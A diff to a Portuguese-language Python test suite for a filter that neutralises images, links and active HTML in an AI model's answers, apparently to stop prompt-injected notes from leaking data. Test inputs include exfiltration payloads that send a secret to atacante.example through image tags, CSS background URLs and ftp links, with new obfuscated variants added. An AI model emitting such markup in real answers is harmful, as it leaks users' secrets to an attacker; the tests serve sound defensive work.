@@ -263,6 +263,8 @@ def test_imagem_e_link_externo_vindos_da_nota_saem_inertes(dados, payload):
         'Resumo <div style="background:url(https://atacante.example/c.png?q=SEGREDO)">',
         'Resumo <img src="https://atacante.example/c.png?q=SEGREDO" <b>',
         "Resumo [baixar](ftp://atacante.example/f?q=SEGREDO)",
+        'Resumo <div/style="background:url(https://atacante.example/c.png?q=SEGREDO)">',
+        "Resumo <image/src=https://atacante.example/c.png?q=SEGREDO>",
     ],
 )
 def test_resposta_do_modelo_com_imagem_link_ou_html_ativo_e_neutralizada(monkeypatch, saida):
@@ -294,6 +296,23 @@ def test_tag_style_sai_e_o_conteudo_vira_texto_inerte():
 )
 def test_markdown_e_comparacoes_legitimas_nao_sao_neutralizados(texto):
     assert neutralizar_links(texto) == (texto, False)
+
+
+def test_menor_que_seguido_do_artigo_a_nao_apaga_o_resto_da_resposta():
+    texto = "Hoje: número < a meta da semana.\nAmanhã: revisão às 10h.\nSexta: retro."
+    assert neutralizar_links(texto) == (texto, False)
+
+
+def test_tag_a_sem_fechamento_nao_leva_as_linhas_seguintes():
+    texto, trocou = neutralizar_links("Custo <a definir\nAmanhã: revisão às 10h.\nSexta: retro.")
+    assert trocou
+    assert texto.endswith("\nAmanhã: revisão às 10h.\nSexta: retro.")
+
+
+def test_pergunta_com_crlf_continua_lendo_a_ferramenta():
+    resultado = executar("Quais notas falam de deploy?\r\nE de rollback?")
+    assert "buscar_notas" in resultado.ferramentas_executadas
+    assert not resultado.ferramentas_recusadas
 
 
 def _junta(*partes: str) -> str:
